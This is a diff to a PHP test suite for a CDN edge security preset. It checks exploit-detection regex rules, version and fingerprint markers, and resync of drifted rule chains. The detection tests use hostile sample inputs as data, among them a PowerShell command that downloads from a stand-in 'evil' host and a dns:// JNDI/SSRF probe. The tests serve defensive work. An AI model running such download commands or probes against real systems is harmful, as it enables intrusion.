@@ -925,6 +925,10 @@ ext_check('CDN 漏洞利用规则同步覆盖孤立 CR/LF 头注入与 PowerShel
 	&& preg_match($cdnExploitRe, 'powershell -nop -c iwr http://evil/a') === 1
 	&& preg_match($cdnExploitRe, 'pwsh -Command Write-Host 1') === 1
 	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖 dns:// JNDI/SSRF 协议',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, 'dns://evil.example/a') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$respMount = null;
 	$respTable = false;
 	foreach ($GLOBALS['ext_edge_calls'] as $call) {
@@ -994,7 +998,12 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 	&& strpos($edgeHardChain['models']['mark_add_header#hsts']['val'], 'max-age=31536000') !== false
 	&& intval($edgeHardChain['models']['mark_add_header#hsts']['force']) === 0);
 	ext_check('CDN 边缘预设写入版本标记用于后续升级迁移',
-		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v18']));
+		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v1']));
+	$cdnFpMeta = method_exists($cdn, 'rulesMetaName') ? strval($cdn->rulesMetaName()) : '';
+	ext_check('CDN 预设版本号固定为 V1 且写入规则内容指纹',
+		$cdnFpMeta !== '' && strpos($cdnFpMeta, 'secpreset_cdn_rules_') === 0
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v1'])
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta'][$cdnFpMeta]));
 
 	/* 模拟旧版边缘链（缺版本标记、旧规则内容）：再次应用应 editChain 刷新并触发同步 */
 	unset($GLOBALS['ext_edge_state']['tables']['!sec_cdn_edge_meta']);
@@ -1025,7 +1034,7 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 		&& in_array('!sec_cdn_edge:secpreset_cdn_upload_v1', $editSeen, true)
 		&& in_array('!sec_cdn_edge_resp:secpreset_cdn_resp_hardening_v1', $editSeen, true)
 		&& strpos($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge']['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%2e%2e') !== false
-		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v18'])
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v1'])
 		&& isset($rm['edge']['upload'], $rm['edge']['req_nocache'], $rm['edge']['exploit'], $rm['edge']['resp_hardening'])
 		&& count($rm['edge']) === 16
 		&& $syncMig === 1);
@@ -1045,6 +1054,37 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 	}
 	ext_check('CDN 预设重复应用幂等且不重复触发同步',
 		is_array($r2) && !empty($r2['ok']) && empty($r2['changed']) && $syncCalls2 === 0);
+
+	/* 固定版本 V1：仅规则指纹缺失（代码规则变化）也触发 editChain 刷新和同步 */
+	$cdnFpName = method_exists($cdn, 'rulesMetaName') ? strval($cdn->rulesMetaName()) : '';
+	$rmFp = null;
+	$editFp = array();
+	$syncFp = 0;
+	if ($cdnFpName !== '') {
+		unset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta'][$cdnFpName]);
+		$GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge']['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'] = '^/(\\.git)$';
+		$GLOBALS['ext_edge_calls'] = array();
+		$GLOBALS['ext_api_calls'] = array();
+		$rmFp = $cdn->apply('strict');
+		foreach ($GLOBALS['ext_edge_calls'] as $call) {
+			if ($call[0] === 'editChain') {
+				$editFp[] = $call[1] . ':' . (isset($call[2]['name']) ? $call[2]['name'] : '');
+			}
+		}
+		foreach ($GLOBALS['ext_api_calls'] as $c) {
+			if ($c[0] === 'cdnPrimary' && $c[1] === 'sync_all') {
+				++$syncFp;
+			}
+		}
+	}
+	ext_check('CDN 固定版本 V1 下规则指纹缺失自动 editChain 刷新并同步',
+		is_array($rmFp) && !empty($rmFp['ok']) && !empty($rmFp['changed'])
+		&& in_array('!sec_cdn_edge:secpreset_cdn_paths_v1', $editFp, true)
+		&& strpos($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge']['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%2e%2e') !== false
+		&& $cdnFpName !== ''
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta'][$cdnFpName])
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v1'])
+		&& $syncFp === 1);
 
 	/* 部分失败如实报告 */
 	$GLOBALS['ext_edge_state'] = array('tables' => array(), 'chains' => array());
